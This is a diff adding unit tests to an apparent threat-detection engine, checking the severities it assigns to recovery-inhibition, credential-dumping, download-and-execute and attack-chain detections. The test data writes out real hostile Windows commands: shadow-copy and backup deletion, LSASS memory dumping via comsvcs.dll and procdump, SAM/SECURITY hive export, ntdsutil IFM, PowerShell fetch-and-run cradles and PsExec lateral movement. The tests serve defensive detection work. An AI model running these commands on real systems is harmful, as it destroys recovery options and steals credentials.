@@ -166,6 +166,105 @@ class RecoveryInhibition(unittest.TestCase):
         self.assertEqual([f.severity for f in titled(fs, "Recovery-inhibiting")], ["high"])
 
 
+class Batch6(unittest.TestCase):
+    """2026-12-15 review findings in the content rules (batch 6, items 6, 7, 10, 13)."""
+
+    def test_two_rules_on_one_record_are_one_act(self):                 # item 6
+        cmd = "cmd /c vssadmin delete shadows /all /quiet & wbadmin delete catalog -quiet"
+        rows = [hay("Shadow Copies Deletion", cmd), hay("Backup Catalog Deleted", cmd)]
+        for r in rows:
+            r["RecordID"] = 77
+        self.assertEqual([f.severity for f in titled(fuse({HAY: rows}), "Recovery-inhibiting")], ["high"])
+
+    def test_a_wmi_delete_of_every_copy_is_not_selective(self):         # item 6
+        for cmd, want in (('wmic shadowcopy where "ID is not null" delete', "high"),
+                          ("wmic shadowcopy where \"ID='{0a1b2c3d-1111-2222-3333-444455556666}'\" delete", "medium"),
+                          ("Get-WmiObject Win32_ShadowCopy | Where-Object {$_.ID -eq '{0a1b2c3d-1111}'} | "
+                           "Remove-WmiObject", "medium")):
+            self.assertEqual([f.severity for f in titled(fuse({HAY: [hay("Shadow Copies Deletion", cmd)]}),
+                                                         "Recovery-inhibiting")], [want], cmd)
+        # every copy deleted one by one within the hour is every copy (event-log rows, one per record)
+        rows = [{"EventTime": f"2026-03-02T10:0{i}:00Z", "Computer": "WS01", "Channel": "Security",
+                 "EventID": 4688, "Detection": {"Name": "T1490-Delete Volume Shadow Copies"},
+                 "EventData": {"CommandLine": f"vssadmin delete shadows /shadow={{0a1b2c3d-{i}{i}{i}{i}}} /quiet"},
+                 "_hostname": "WS01", "_client_id": "C.WS01"} for i in range(3)]
+        self.assertEqual([f.severity for f in titled(fuse({"DetectRaptor.Windows.Detection.Evtx": rows}),
+                                                     "Recovery-inhibiting")], ["high"])
+        self.assertEqual([f.severity for f in titled(fuse({"DetectRaptor.Windows.Detection.Evtx": rows[:2]}),
+                                                     "Recovery-inhibiting")], ["medium"])
+
+    def test_pairing_is_one_pass_and_still_pairs(self):                 # item 13
+        def h(i, kind, rec, minute):
+            e = type("E", (), {})()
+            e.id, e.attrs = f"e{i}", {"win_ids": [rec]}
+            e.first_seen = f"2026-03-02T{10 + minute // 60:02d}:{minute % 60:02d}:00Z"
+            return (e, kind, f"cmd {kind} {i}", False)
+        same = [h(i, "shadow copies deleted", f"r{i}", i % 50) for i in range(5000)]
+        self.assertFalse(R._two_acts(same))                           # one kind never pairs
+        self.assertTrue(R._two_acts(same + [h(9999, "boot recovery disabled", "rX", 30)]))
+        self.assertFalse(R._two_acts([h(1, "shadow copies deleted", "r1", 0),
+                                      h(2, "boot recovery disabled", "r1", 5)]))      # one record
+        self.assertFalse(R._two_acts([h(1, "shadow copies deleted", "r1", 0),
+                                      h(2, "boot recovery disabled", "r2", 90)]))     # over an hour apart
+
+    def test_fetch_and_run_words_in_a_comment_or_string_are_text(self):  # item 7
+        for script in ("Write-Output 'iex (iwr https://example.org/script)'",
+                       "# example: iex (iwr https://example.org/script)\nGet-Date",
+                       "<# iex (New-Object Net.WebClient).DownloadString('http://x') #>\nGet-Date"):
+            fs = fuse({HAY: [hay("Suspicious PowerShell", f"{PS} -enc {enc(script)}")]})
+            self.assertEqual([(f.title, f.severity) for f in titled(fs, "download-and-execute")],
+                             [("PowerShell contains download-and-execute text on WS01", "medium")], script)
+        # an apostrophe in a double-quoted string does not hide the real cradle after it
+        script = 'Write-Host "Don\'t stop"; ' + CRADLE
+        fs = fuse({HAY: [hay("Suspicious PowerShell", f"{PS} -enc {enc(script)}")]})
+        self.assertEqual([f.severity for f in titled(fs, "decodes to download-and-execute")], ["high"])
+
+    def test_credential_dumping_by_content(self):                       # item 10
+        for cmd in (r"rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 620 C:\Users\Public\l.dmp full",
+                    r"rundll32 comsvcs.dll #24 620 C:\t\a.bin full",
+                    r"procdump64.exe -accepteula -ma lsass.exe C:\t\l.dmp",
+                    r"reg.exe save HKLM\SAM C:\Users\Public\s.hiv",
+                    r'reg save "HKLM\SECURITY" sec.hiv',
+                    r'ntdsutil.exe "ac i ntds" "ifm" "create full C:\t" q q'):
+            fs = titled(fuse({HAY: [hay("Some Rule", cmd)]}), "Credential dumping")
+            self.assertEqual([f.severity for f in fs], ["high"], cmd)
+            self.assertTrue(fs[0].mitre[0].startswith("T1003"))
+        for cmd in (r"reg save HKLM\SOFTWARE\Vendor C:\t\v.hiv", "procdump -ma notepad.exe",
+                    r"rundll32.exe C:\Windows\System32\comsvcs.dll,ServiceMain"):
+            self.assertEqual(titled(fuse({HAY: [hay("Some Rule", cmd)]}), "Credential dumping"), [], cmd)
+        # the same command on most hosts on several days: a product's routine, medium
+        hosts = [f"PC{i:02d}" for i in range(12)]
+        rows = [hay("Other Rule", "notepad.exe", host=h) for h in hosts]
+        rows += [hay("Hive Backup", r"reg save HKLM\SYSTEM C:\backup\sys.hiv", host=h, ts=f"2026-03-0{d}T02:00:00Z")
+                 for h in hosts[:8] for d in (2, 4, 6)]
+        fs = titled(fuse({HAY: rows}), "Credential dumping")
+        self.assertTrue(fs and all(f.severity == "medium" for f in fs))
+
+    def test_a_detectraptor_only_attack_chain_is_a_burst(self):         # item 10
+        def evtx(rule, minute, cmd):
+            return {"EventTime": f"2026-03-01T10:{minute:02d}:00Z", "Computer": "WS40", "Channel": "Security",
+                    "EventID": 4688, "Detection": {"Name": rule},
+                    "EventData": {"NewProcessName": cmd.split(" ")[0], "CommandLine": cmd},
+                    "Message": "A new process has been created.", "_hostname": "WS40", "_client_id": "C.WS40"}
+        rows = [evtx("T1033-Whoami Execution", 0, r"C:\Windows\System32\whoami.exe /all"),
+                evtx("T1087.002-Domain Group Discovery", 2, r'C:\Windows\System32\net.exe group "domain admins" /domain'),
+                evtx("T1003.001-Lsass Dump", 5, r"C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, "
+                                                r"MiniDump 620 C:\Users\Public\l.dmp full"),
+                evtx("T1003.002-Registry Hive Export", 7, r"C:\Windows\System32\reg.exe save HKLM\SAM C:\Users\Public\s.hiv"),
+                evtx("T1569.002-PsExec Service Start", 11, r"C:\Users\Public\PsExec64.exe \\srv01 -s cmd.exe")]
+        ents, rels = map_agentic({"DetectRaptor.Windows.Detection.Evtx": rows}, run_id="r1")
+        g = correlate.assemble("c", [(ents, rels)], ["r1"], min_severity="medium",
+                               window={"start": "2026-03-01T00:00:00Z", "end": "2026-03-02T00:00:00Z"})
+        (burst,) = titled(g.findings, "Burst of 5 detections")
+        self.assertEqual("high", burst.severity)
+        self.assertEqual(2, len(titled(g.findings, "Credential dumping")))
+        # three detections, one technique, credential dumping among them: still a burst
+        g = correlate.assemble("c", [map_agentic({"DetectRaptor.Windows.Detection.Evtx": rows[1:4]}, run_id="r1")],
+                               ["r1"], min_severity="medium",
+                               window={"start": "2026-03-01T00:00:00Z", "end": "2026-03-02T00:00:00Z"})
+        self.assertEqual(1, len(titled(g.findings, "Burst of 3 detections")))
+
+
 class SuidShell(unittest.TestCase):
     def row(self, path, host="lnx01", day=2):
         return {"OSPath": path, "Mtime": f"2026-03-{day:02d}T10:00:00Z", "_hostname": host, "_client_id": f"C.{host}"}
